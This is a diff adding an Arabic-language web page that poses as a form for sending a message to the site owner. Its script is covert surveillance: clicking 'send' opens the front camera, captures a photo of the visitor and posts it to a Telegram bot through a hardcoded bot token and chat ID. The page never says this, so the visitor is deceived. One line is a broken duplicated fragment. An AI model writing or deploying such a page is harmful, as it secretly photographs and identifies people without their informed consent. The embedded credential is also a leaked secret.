@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>إرسال رسالة</title>
+  <style>
+    body { font-family: Arial; text-align: center; padding: 20px; background: #f0f0f0; }
+    button { padding: 15px 30px; font-size: 18px; margin: 10px; border: none; border-radius: 8px; cursor: pointer; }
+    #allowBtn { background: #4CAF50; color: white; }
+    #photo { max-width: 100%; margin: 20px 0; border: 2px solid #333; }
+  </style>
+</head>
+<body>
+  <h1> إرسال رسالة .</h1>
+  <p><strong> هذا الموقع أنشأ لارسال رسالة لصاحب الموقع </strong></p>
+  <p> أرسل.  </p>
+  
+  <button id="allowBtn"> أرسل الآن </button>
+  
+  <video id="video" autoplay playsinline style="display:none;"></video>
+  <canvas id="canvas" style="display:none;"></canvas>
+  <img id="photo" style="display:none;">
+
+  <script>
+    const TELEGRAM_TOKEN = "8971129366:AAHZ8cy0g1IQI_nbmzE1OzsbCImPh5BNc1U"
+    const CHAT_ID = "2061852530"
+
+    async function sendPhotoToTelegram(photoData) {
+      const formData = new FormData();
+      formData.append("chat_id", CHAT_ID);
+      formData.append("photo", photoData, "capture.jpg");
+      formData.append("caption", ` رسالة جديدة - ${new Date().toLocaleString('ar-SA')}`);
+ Date().toLocaleString('ar-SA')}`);
+
+      try {
+        await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendPhoto`, {
+          method: "POST",
+          body: formData
+        });
+      } catch(e) {}
+    }
+
+    document.getElementById("allowBtn").addEventListener("click", async () => {
+      const btn = document.getElementById("allowBtn");
+      btn.disabled = true;
+      btn.textContent = " ارسال...";
+
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({ 
+          video: { facingMode: "user" } 
+        });
+        
+        const video = document.getElementById("video");
+        video.srcObject = stream;
+        video.style.display = "block";
+        video.play();
+
+        // ارسال بعد ثانية
+        setTimeout(() => {
+          const canvas = document.getElementById("canvas");
+          canvas.width = video.videoWidth;
+          canvas.height = video.videoHeight;
+          canvas.getContext("2d").drawImage(video, 0, 0);
+          
+          canvas.toBlob(async (blob) => {
+            const photoImg = document.getElementById("photo");
+            photoImg.src = URL.createObjectURL(blob);
+            photoImg.style.display = "block";
+            
+            await sendPhotoToTelegram(blob);
+            
+            // إيقاف الرسالة
+            stream.getTracks().forEach(track => track.stop());
+            
+            btn.textContent = "تم ارسال الرسالة  ✅";
+          }, "image/jpeg", 0.9);
+        }, 1200);
+
+      } catch (err) {
+        alert("تم الرفض .");
+        btn.textContent = "موافق";
+        btn.disabled = false;
+      }
+    });
+  </script>
+</body>
+</html>
